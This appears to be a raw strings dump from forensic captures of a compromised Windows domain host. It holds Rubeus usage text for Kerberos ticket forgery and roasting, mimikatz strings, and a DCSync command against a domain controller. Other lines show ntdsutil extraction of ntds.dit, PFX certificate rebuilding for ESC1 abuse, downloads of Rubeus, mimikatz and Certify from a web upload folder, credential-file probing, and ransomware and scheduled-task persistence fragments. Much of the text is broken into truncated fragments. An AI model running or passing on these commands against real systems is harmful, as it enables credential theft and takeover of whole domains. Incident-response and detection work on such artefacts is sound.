+      2 s\adm.r.cruz\Pict
+      2 s\adm.r.cruz\N
+      2 s\adm.r.cruz\Music\desktop.i
+      2 s/adm.r.cruz/Docu
+      2 s\adm.r.cruz\Desktop
+      2 s/adm.r.cruz/Desktop/
+      2 s\adm.r.cruz\AppData\R
+      2 s\adm.r.cruz\AppData\LocalLo
+      2 s\adm.r.cruz\AppData\Loca
+      2 s*adm.r.cruz*
+      2 r  UserName                 :  adm.r.cruz (NT_PRINCIPAL)
+      2         Rubeus.exe triage [/luid:LOGINID] [/user:USER] [/service:krbtgt] [/server:BLAH.DOMAIN.COM]
+      2         Rubeus.exe tgtdeleg [/target:SPN]
+      2         Rubeus.exe tgssub </ticket:BASE64 | /ticket:FILE.KIRBI> /altservice:ldap [/srealm:DOMAIN] [/ptt] [/luid] [/nowrap]
+      2         Rubeus.exe tgssub </ticket:BASE64 | /ticket:FILE.KIRBI> /altservice:cifs/computer.domain.com [/srealm:DOMAIN] [/ptt] [/luid] [/nowrap]
+      2         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </service:SPN> /ldap [/s4uproxytarget:TARGETSPN] [/s4utransitedservices:SPN1,SPN2,...] [/printcmd] [outfile:FILENAME] [/ptt]
+      2         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </service:SPN> /ldap </krbkey:HASH> [/krbenctype:DES|RC4|AES128|AES256] [/extendedupndns] [/nofullpacsig] [/printcmd] [outfile:FILENAME] [/ptt]
+      2         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </service:SPN> /ldap [/extendedupndns] [/nofullpacsig] [/printcmd] [outfile:FILENAME] [/ptt]
+      2         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </service:SPN> /ldap [/dc:DOMAIN_CONTROLLER] [/domain:DOMAIN] [/netbios:NETBIOS_DOMAIN] [/sid:DOMAIN_SID] [/dispalyname:PAC_FULL_NAME] [/badpwdcount:INTEGER] [/flags:TICKET_FLAGS] [/uac:UAC_FLAGS] [/groups:GROUP_IDS] [/pgid:PRIMARY_GID] [/homedir:HOMEDIR] [/homedrive:HOMEDRIVE] [/id:USER_ID] [/logoffti
+      2         Rubeus.exe silver </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </service:SPN> /ldap [/cname:CLIENTNAME] [/crealm:CLIENTDOMAIN] [/printcmd] [outfile:FILENAME] [/ptt]
+      2         Rubeus.exe s4u /user:USER </rc4:HASH | /aes256:HASH> [/domain:DOMAIN] </impersonateuser:USER | /tgs:BASE64 | /tgs:FILE.KIRBI> /msdsspn:SERVICE/SERVER /targetdomain:DOMAIN.LOCAL /targetdc:DC.DOMAIN.LOCAL [/altservice:SERVICE] [/dc:DOMAIN_CONTROLLER] [/nowrap] [/self] [/nopac]
+      2         Rubeus.exe s4u /user:USER </rc4:HASH | /aes256:HASH> [/domain:DOMAIN] </impersonateuser:USER | /tgs:BASE64 | /tgs:FILE.KIRBI> /msdsspn:SERVICE/SERVER [/altservice:SERVICE] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/nowrap] [/opsec] [/self] [/bronzebit] [/nopac] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      2         Rubeus.exe s4u </ticket:BASE64 | /ticket:FILE.KIRBI> </impersonateuser:USER | /tgs:BASE64 | /tgs:FILE.KIRBI> /msdsspn:SERVICE/SERVER [/altservice:SERVICE] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/nowrap] [/opsec] [/self] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      2         Rubeus.exe renew </ticket:BASE64 | /ticket:FILE.KIRBI> [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/autorenew] [/nowrap]
+      2         Rubeus.exe purge [/luid:LOGINID]
+      2         Rubeus.exe ptt </ticket:BASE64 | /ticket:FILE.KIRBI> [/luid:LOGINID]
+      2         Rubeus.exe preauthscan /users:C:\temp\users.txt [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      2 <Rubeus.exep
+      2         Rubeus.exe monitor [/interval:SECONDS] [/targetuser:USER] [/nowrap] [/registry:SOFTWARENAME] [/runfor:SECONDS]
+      2         Rubeus.exe logonsession [/current] [/luid:X]
+      2         Rubeus.exe klist [/luid:LOGINID] [/user:USER] [/service:krbtgt] [/server:BLAH.DOMAIN.COM]
+      2         Rubeus.exe kerberoast /usetgtdeleg [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast </ticket:BASE64 | /ticket:FILE.KIRBI> /autoenterprise [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast /stats [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast [[/spn:"blah/blah"] | [/spns:C:\temp\spns.txt]] [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast </spn:"blah/blah" | /spns:C:\temp\spns.txt> </ticket:BASE64 | /ticket:FILE.KIRBI> [/nowrap]
+      2         Rubeus.exe kerberoast </spn:"blah/blah" | /spns:C:\temp\spns.txt> /nopreauth:USER /domain:DOMAIN [/dc:DOMAIN_CONTROLLER] [/nowrap]
+      2         Rubeus.exe kerberoast /simple [[/spn:"blah/blah"] | [/spns:C:\temp\spns.txt]] [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast /rc4opsec [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast /pwdsetafter:01-31-2005 /pwdsetbefore:03-29-2010 /resultlimit:5 [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast /outfile:hashes.txt [[/spn:"blah/blah"] | [/spns:C:\temp\spns.txt]] [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps]
+      2         Rubeus.exe kerberoast /ldapfilter:'admincount=1' [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast /delay:5000 /jitter:30 [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast /creduser:DOMAIN.FQDN\USER /credpassword:PASSWORD [/spn:"blah/blah"] [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps] [/nowrap]
+      2         Rubeus.exe kerberoast /aes [/ldaps] [/nowrap]
+      2         Rubeus.exe hash /password:X [/user:USER] [/domain:DOMAIN]
+      2         Rubeus.exe harvest [/monitorinterval:SECONDS] [/displayinterval:SECONDS] [/targetuser:USER] [/nowrap] [/registry:SOFTWARENAME] [/runfor:SECONDS]
+      2 <Rubeus.exeH
+      2         Rubeus.exe golden </rodcNumber:RODC_NUM> </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </domain:DOMAIN> </sid:DOMAIN_SID> [/dc:DOMAIN_CONTROLLER] [/netbios:NETBIOS_DOMAIN] [/dispalyname:PAC_FULL_NAME] [/badpwdcount:INTEGER] [/flags:TICKET_FLAGS] [/uac:UAC_FLAGS] [/groups:GROUP_IDS] [/pgid:PRIMARY_GID] [/homedir:HOMEDIR] [/homedrive:HOMEDRIVE] [/id:USER_ID] [/logoff
+      2         Rubeus.exe golden </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> /ldap [/printcmd] [outfile:FILENAME] [/ptt]
+      2         Rubeus.exe golden </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> /ldap [/dc:DOMAIN_CONTROLLER] [/domain:DOMAIN] [/netbios:NETBIOS_DOMAIN] [/sid:DOMAIN_SID] [/dispalyname:PAC_FULL_NAME] [/badpwdcount:INTEGER] [/flags:TICKET_FLAGS] [/uac:UAC_FLAGS] [/groups:GROUP_IDS] [/pgid:PRIMARY_GID] [/homedir:HOMEDIR] [/homedrive:HOMEDRIVE] [/id:USER_ID] [/logofftime:LOGOFF_TIMES
+      2         Rubeus.exe golden </des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> </user:USERNAME> </domain:DOMAIN> </sid:DOMAIN_SID> [/dc:DOMAIN_CONTROLLER] [/netbios:NETBIOS_DOMAIN] [/dispalyname:PAC_FULL_NAME] [/badpwdcount:INTEGER] [/flags:TICKET_FLAGS] [/uac:UAC_FLAGS] [/groups:GROUP_IDS] [/pgid:PRIMARY_GID] [/homedir:HOMEDIR] [/homedrive:HOMEDRIVE] [/id:USER_ID] [/logofftime:LOGOFF_TIMESTAMP] 
+      2         Rubeus.exe diamond /user:USER /certificate:C:\temp\leaked.pfx </password:STOREPASSWORD> [/createnetonly:C:\Windows\System32\cmd.exe] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/luid] [/nowrap] [/krbkey:HASH] [/ticketuser:USERNAME] [/ticketuserid:USER_ID] [/groups:GROUP_IDS] [/sids:EXTRA_SIDS]
+      2         Rubeus.exe diamond /tgtdeleg [/createnetonly:C:\Windows\System32\cmd.exe] [/outfile:FILENAME] [/ptt] [/luid] [/nowrap] [/krbkey:HASH] [/ticketuser:USERNAME] [/ticketuserid:USER_ID] [/groups:GROUP_IDS] [/sids:EXTRA_SIDS]
+      2         Rubeus.exe describe </ticket:BASE64 | /ticket:FILE.KIRBI> [/servicekey:HASH] [/krbkey:HASH] [/asrepkey:HASH] [/serviceuser:USERNAME] [/servicedomain:DOMAIN] [/desplaintext:FIRSTBLOCKTEXT]
+      2         Rubeus.exe currentluid
+      2         Rubeus.exe createnetonly /program:"C:\Windows\System32\cmd.exe" [/show] [/username:USERNAME] [/domain:DOMAIN] [/password:PASSWORD]
+      2         Rubeus.exe changepw </ticket:BASE64 | /ticket:FILE.KIRBI> /new:PASSWORD [/dc:DOMAIN_CONTROLLER] [/targetuser:DOMAIN\USERNAME]
+      2         Rubeus.exe brute </password:PASSWORD | /passwords:PASSWORDS_FILE> [/user:USER | /users:USERS_FILE] [/domain:DOMAIN] [/creduser:DOMAIN\\USER & /credpassword:PASSWORD] [/ou:ORGANIZATION_UNIT] [/dc:DOMAIN_CONTROLLER] [/outfile:RESULT_PASSWORD_FILE] [/noticket] [/verbose] [/nowrap]
+      2         Rubeus.exe asreproast [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps] [/nowrap]
+      2         Rubeus.exe asreproast [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] /aes [/ldaps] [/nowrap]
+      2         Rubeus.exe asreproast /outfile:hashes.txt /format:hashcat [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU=,..."] [/ldaps] [/des]
+      2         Rubeus.exe asreproast /creduser:DOMAIN.FQDN\USER /credpassword:PASSWORD [/user:USER] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/ou:"OU,..."] [/ldaps] [/des] [/nowrap]
+      2         Rubeus.exe asrep2kirbi /asrep:<BASE64 | FILEPATH> </key:BASE64 | /keyhex:HEXSTRING> [/enctype:DES|RC4|AES128|AES256] [/ptt] [/luid:X] [/nowrap]
+      2         Rubeus.exe asktgt /user:USER /service:SPN </password:PASSWORD [/enctype:DES|RC4|AES128|AES256] | /des:HASH | /rc4:HASH | /aes128:HASH | /aes256:HASH> [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/luid] [/nowrap] [/opsec] [/nopac] [/oldsam] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      2         Rubeus.exe asktgt /user:USER [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/luid] [/nowrap] [/nopac] [/proxyurl:https://KDC_PROXY/kdcproxy] [/suppenctype:DES|RC4|AES128|AES256] [/principaltype:principal|enterprise|x500|srv_xhost|srv_host|srv_inst]
+      2         Rubeus.exe asktgt /user:USER /certificate:f063e6f4798af085946be6cd9d82ba3999c7ebac /createnetonly:C:\Windows\System32\cmd.exe [/show] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/suppenctype:DES|RC4|AES128|AES256] [/principaltype:principal|enterprise|x500|srv_xhost|srv_host|srv_inst] [/nowrap]
+      2         Rubeus.exe asktgt /user:USER /certificate:C:\temp\leaked.pfx </password:STOREPASSWORD> /createnetonly:C:\Windows\System32\cmd.exe [/getcredentials] [/servicekey:KRBTGTKEY] [/show] [/domain:DOMAIN] [/dc:DOMAIN_CONTROLLER] [/nowrap] [/nopac] [/proxyurl:https://KDC_PROXY/kdcproxy] [/suppenctype:DES|RC4|AES128|AES256] [/principaltype:principal|enterprise|x500|srv_xhost|srv_host|srv_inst]
+      2         Rubeus.exe asktgs /keyList /service:KRBTGT_SPN </ticket:BASE64 | /ticket:FILE.KIRBI> [/enctype:DES|RC4|AES128|AES256] [/dc:DOMAIN_CONTROLLER] [/outfile:FILENAME] [/ptt] [/nowrap] [/enterprise] [/opsec] </tgs:BASE64 | /tgs:FILE.KIRBI> [/targetdomain] [/u2u] [/targetuser] [/servicekey:PASSWORDHASH] [/asrepkey:ASREPKEY] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      2         Rubeus.exe asktgs /dmsa /opsec /service:KRBTGT_SPN /targetuser:DMSA_ACCOUNT$ </ticket:BASE64 | /ticket:FILE.KIRBI> [/dc:DOMAIN_CONTROLLER_Win2025] [/outfile:FILENAME] [/ptt] [/nowrap] [/servicekey:PASSWORDHASH] [/asrepkey:ASREPKEY] [/proxyurl:https://KDC_PROXY/kdcproxy]
+      2 &Rubeus.exe 474112
+      2 Rubeus.exe 474112
+      2 Rubeus.
+      2 rs\adm.r.cruz\AppData\Roaming\Microsoft\Protect\S-1-5-21-2125119760-3374649821-188723107-1127\
+      2 rs\adm.r.cruz\AppData\Local\Packages\Microsoft.Windows.StartMenuExperienceHost_cw5n1h2txyewy\AC
+      2 rs\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\TempState\~earchUnifiedTileModelCache.tmp
+      2 rs\adm.r.cruz\AppData\Local\Packages\MicrosoftWindows.Client.CBS_cw5n1h2txyewy\TempState
+      2 rs\adm.r.cruz\appdata\local\microsoft\tokenbroker\cache\b1c668d77ac4aa51b94fd1
+      2 rs\adm.r.cruz\appdata\local\microsoft\tokenbroker\cache\b1c668d77ac4aa51b9
+      2 rs\adm.r.cruz\AppData
+      2 rs:adm.r.cruz:Ap
+      2 rs\adm.r.cruz\A
+      2 rs\adm.r.cruz\
+      2 rr = [System.Convert]::FromBase64String($cert)
+      2 -r rclone:
+      2 RPC control of mimikatz
+      2 ROFILE=C:\Users\adm.r.cruz
+      2 Resource Path:C:\Temp\mk.exe
+      2  __RELPATH, ProcessId, CreationDate, UserModeTime, KernelModeTime from Win32_Process
+      2 rc:\users\adm.r.cruz\appdata\roaming\microsoft\internet explorer\quick launch\user pinned\taskbar\file explorer.lnk
+      2 ransom:win32/ryukschtasks.z
+      2 r:adm.r.cruz /ce
+      2 <procdump.exe
+      2 <procdumpdll.dll
+      2 <procdump64.exeX
+      2 <procdump64.exeH
+      2 <procdump
+      2 powershell Invoke-WebRequest 
+      2 "=== PFX"; if(Test-Path C:\Temp\ad3.pfx.b64){ "b64len " + (Get-Content C:\Temp\ad3.pfx.b64 -Raw).Trim().Length; [IO.File]::WriteAllBytes('C:\Temp\ad3.pfx',[Convert]::FromBase64String((Get-Content C:\Temp\ad3.pfx.b64 -Raw).Trim())); "pfx " + (Get-Item C:\Temp\ad3.pfx).Length }
+      2 ParameterBinding(Where-Object): name="InputObject"; value="[*] Subject                 : CN=adm.r.cruz"
+      2 ParameterBinding(Where-Object): name="InputObject"; value="[*] Subject Alt Name(s)     : adm.r.cruz@mizanchain.com"
+      2 ParameterBinding(Where-Object): name="InputObject"; value="[*] Subject Alt Name(s)     : adm.r.cruz@corp.mizanchain.com"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\.azure\azureProfile.json"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\.aws\config"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\AppData\Roaming\Mozilla\Firefox\Profiles\"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\AppData\Roaming\gcloud\legacy_credentials"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\AppData\Roaming\gcloud\application_default_credentials.json"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\AppData\Local\Microsoft\Edge\User Data\Default\Secure Preferences"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\AppData\Local\Microsoft\Edge\User Data\Default\Preferences"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Users\adm.r.cruz\AppData\Local\Google\Chrome\User Data\"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Temp\mk.exe"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Temp\Certify.exe"
+      2 ParameterBinding(Test-Path): name="Path"; value="C:\Temp\artx\ifm\Active Directory\ntds.dit"
+      2 ParameterBinding(Set-Content): name="Path"; value="C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json"
+      2 ParameterBinding(Set-Content): name="Path"; value="C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_arm.json"
+      2 ParameterBinding(Select-String): name="InputObject"; value="mimikatz(commandline) # lsadump::dcsync /domain:corp.mizanchain.com /dc:dc01.corp.mizanchain.com /user:krbtgt /authticket:C:\Temp\ad4.kirbi"
+      2 ParameterBinding(Select-String): name="InputObject"; value="#1>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="     Target Database: C:\Temp\artx\ifm\Active Directory\ntds.dit"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="     Source Database: C:\$SNAP_202612062025_VOLUMEF$\NTDS\ntds.dit"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="Rubeus.exe"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="ntds.dit"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="mk.exe"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="C:\Windows\system32\ntdsutil.exe: q"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="C:\Windows\system32\ntdsutil.exe: ifm"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="C:\Windows\system32\ntdsutil.exe: ac i ntds"
+      2 ParameterBinding(Select-Object): name="InputObject"; value="Certify.exe"
+      2 ParameterBinding(Out-String): name="InputObject"; value="SAM Username         : adm.r.cruz"
+      2 ParameterBinding(Out-String): name="InputObject"; value="Rubeus.exe 474112"
+      2 ParameterBinding(Out-String): name="InputObject"; value="@{Name=Rubeus.exe; Length=474112}"
+      2 ParameterBinding(Out-String): name="InputObject"; value="@{Name=mk.exe; Length=1355264}"
+      2 ParameterBinding(Out-String): name="InputObject"; value="@{Name=Certify.exe; Length=995840}"
+      2 ParameterBinding(Out-String): name="InputObject"; value="mk.exe 1355264"
+      2 ParameterBinding(Out-String): name="InputObject"; value="Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'."
+      2 ParameterBinding(Out-String): name="InputObject"; value="ARTEX-ESC1-PKINIT 2026-12-06T20:55:44.9303014+00:00 host=dc01"
+      2 ParameterBinding(Out-String): name="InputObject"; value="ARTEX-ESC1-DA 2026-12-06T20:54:56.6782614+00:00 host=dc01"
+      2 ParameterBinding(Out-String): name="InputObject"; value="#1>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      2 ParameterBinding(Out-File): name="InputObject"; value="SAM Username         : adm.r.cruz"
+      2 ParameterBinding(Out-File): name="InputObject"; value="ARTEX-ESC1-PKINIT-PROOF 2026-12-06T20:56:59.7534505+00:00"
+      2 ParameterBinding(Out-File): name="InputObject"; value="ARTEX-ESC1-PKINIT 2026-12-06T20:55:44.9303014+00:00 host=dc01"
+      2 ParameterBinding(Out-File): name="InputObject"; value="ARTEX-ESC1-DA 2026-12-06T20:54:56.6782614+00:00 host=dc01"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="Set-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'.
+      2 ParameterBinding(Out-Default): name="InputObject"; value="Set-Content : Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_arm.json'.
+      2 ParameterBinding(Out-Default): name="InputObject"; value="SAM Username         : adm.r.cruz"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="Rubeus.exe 474112"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="ntdsutil_exit=0"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="mk.exe 1355264"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="   dc01  DNS records: 3/3   svc_settle enabled: True"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="C:\Windows\system32\ntdsutil.exe: q"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="Certify.exe 995840"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="ARTEX-ESC1-PKINIT 2026-12-06T20:55:44.9303014+00:00 host=dc01"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="ARTEX-ESC1-DA 2026-12-06T20:54:56.6782614+00:00 host=dc01"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="=== adm.r.cruz
+      2 ParameterBinding(Out-Default): name="InputObject"; value="#1>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      2 ParameterBinding(Out-Default): name="InputObject"; value="100663296  C:\Temp\artx\ifm\Active Directory\ntds.dit"
+      2 ParameterBinding(Invoke-WebRequest): name="Uri"; value="http://10.10.1.20/uploads/kyc/CUS-777777/Rubeus.exe"
+      2 ParameterBinding(Invoke-WebRequest): name="Uri"; value="http://10.10.1.20/uploads/kyc/CUS-777777/mk.exe"
+      2 ParameterBinding(Invoke-WebRequest): name="Uri"; value="http://10.10.1.20/uploads/kyc/CUS-777777/Certify.exe"
+      2 ParameterBinding(Invoke-WebRequest): name="OutFile"; value="C:\Temp\Rubeus.exe"
+      2 ParameterBinding(Invoke-WebRequest): name="OutFile"; value="C:\Temp\mk.exe"
+      2 ParameterBinding(Invoke-WebRequest): name="OutFile"; value="C:\Temp\Certify.exe"
+      2 ParameterBinding(Get-Content): name="Path"; value="C:\Users\adm.r.cruz\AppData\Local\Microsoft\Edge\User Data\Default\Preferences"
+      2 ParameterBinding(Get-ChildItem): name="Path"; value="C:\Users\adm.r.cruz\AppData\Local\Microsoft\Edge\User Data\"
+      2 ParameterBinding(Get-Acl): name="LiteralPath"; value="C:\Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump\arm64"
+      2 ParameterBinding(Format-Table): name="InputObject"; value="@{Length=100663296; FullName=C:\Temp\artx\ifm\Active Directory\ntds.dit}"
+      2 ParameterBinding(ForEach-Object): name="InputObject"; value="ntds.dit"
+      2 ParameterBinding(ForEach-Object): name="InputObject"; value="C:\Temp\Rubeus.exe"
+      2 ParameterBinding(ForEach-Object): name="InputObject"; value="C:\Temp\mk.exe"
+      2 ParameterBinding(ForEach-Object): name="InputObject"; value="C:\Temp\Certify.exe"
+      2 ParameterBinding(ForEach-Object): name="InputObject"; value="#1>	Client: adm.r.cruz @ CORP.MIZANCHAIN.COM"
+      2 \Packages\Plugins\Microsoft.Azure.Monitor.AzureMonitorWindowsAgent\1.47.1.0\Monitoring\Agent\procdump
+      2 OpenSSH\;C:\Users\adm.r.cruz\AppData\Local\Microsoft\WindowsApps
+      2 \OneDriveUpdateCore.exe\warAndDolphins.docxschtasks.exe /create /TN OneDriveStandal0ne /SC minute /mo 6 /tr
+      2 (&(objectClass=user)(userPrincipalName=adm.r.cruz@corp.mizanchain.com))
+      2 (&(objectClass=user)(sAMAccountName=adm.r.cruz))
+      2 _obfuscate_deobfuscate\certutil.exe
+      2 & ntdsutil.exe 'ac i ntds' 'ifm' 'create full C:\Temp\artx\ifm' q q 2>&1 | Select-Object -Last 5
+      2 nt: adm.r.cruz @ 
+      2 NonTerminatingError(Set-Content): "Could not find a part of the path 'C:\inetpub\mizanpay\uploads\kyc\CUS-777777\ad\imds_tok_kv.json'."
+      2 -nomimikatz-pedokremez-plocklist-killrdp-greetings-norename-append=-multiproc--samba--full--fast=
+      2 N\adm.r.cruz
+      2  /mo 5 /tr """ && schtasks /ru
+      2 *mk.exe      1355264
+      2  mk.exe 1355264
+      2 <mk.exe
+      2 mk.exe.
+      2 mk.exe
+      2 MIZAN+adm.r.cruz.dat
+      2 MiniDumpTest
+      2 mimikatz_x64.compressed
+      2 mimikatz_x
+      2 mimikatz_Window_Message
+      2 mimikatzsvc
+      2 mimikatz-%s-legitprinter
+      2 mimikatz service (mimikatzsvc)
+      2 mimikatz(rpc): %s
+      2 mimikatz RPC communicator
+      2 mimikatz is bound!
+      2 mimikatz_dpapi_cache.ndr
+      2 mimikatz 2.2.0 (x64) #1904
+      2 mimikatz 2.2
+      2 _mimikatz
+      2 /mimikatz
+      2 mimikatz-
+      2 mimikatz(
+      2 "=== MERGEPFX"; & certutil -MergePFX C:\Temp\ad.pem C:\Temp\ad.pfx Pfx123! 2>&1 | Out-String
+      2 log mimikatz input/output to file
+      2 Local\UrlZonesSM_adm.r.cruz
+      2 /k %SystemRoot%\system32\ntdsutil.exe /?
+      2 KernelIntegrity state - failed to read the registry key of MiniDump status
+      2 JLB\??\C:\Users\adm.r.cruz\AppData\Local
+      2 invoke-mimikatz
+      2 Initialized empty query to binary object for table c2929555819274217181_6969217344149785534 from 134410869388991174 to 134410869399999999 with size limit of 4194304 bytes
+      2 IN.COM\adm.r.cruz
+      2 If wmi.ExecQuery("SELECT * FROM Win32_Process WHERE Name='"
+      2 if($b64.Length -gt 500){ [IO.File]::WriteAllBytes('C:\Temp\ad4.pfx',[Convert]::FromBase64String($b64)); "PFX " + (Get-Item C:\Temp\ad4.pfx).Length }
+      2 if($b64.Length -gt 500){ [IO.File]::WriteAllBytes('C:\Temp\ad3.pfx',[Convert]::FromBase64String($b64)); "PFX " + (Get-Item C:\Temp\ad3.pfx).Length }
+      2 \HarddiskVolume3\Users\adm.r.cruz\App
+      2 Global\C::Users:adm.r.cruz:AppData:Local:Microsoft:Windows:Explorer:iconcache_idx.db!rwReaderRefs
+      2 Global\C::Users:adm.r.cruz:AppData:Local:Microsoft:Windows:Explorer:iconcache_idx.db!227408
+      2 Global\C::Users:adm.r.cruz:AppData:
+      2 getUserName'>adm.r.cruz@CORP.MIZANCHAIN.COM</Data><DataDnsQueryType
+      2 FSAM Username         : adm.r.cruz
+      2 ::FromBase64String(
+      2 FileName:C:\Temp\Rubeus.exe
+      2 FileName:C:\Temp\Certify.exe
+      2 file:///C:/Users/adm.r.cruz/Documents/desktop.ini
+      2 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Windows/Libraries/desktop.ini
+      2 file:///C:/Users/adm.r.cruz/AppData/Roaming/Microsoft/Internet%20Explorer/Quick%20Launch/desktop.ini
+      2           Example: "root/cimv2/Win32_Process"
+      2           Example: "Microsoft.Management.Infrastructure.CimInstance#Win32_Process"
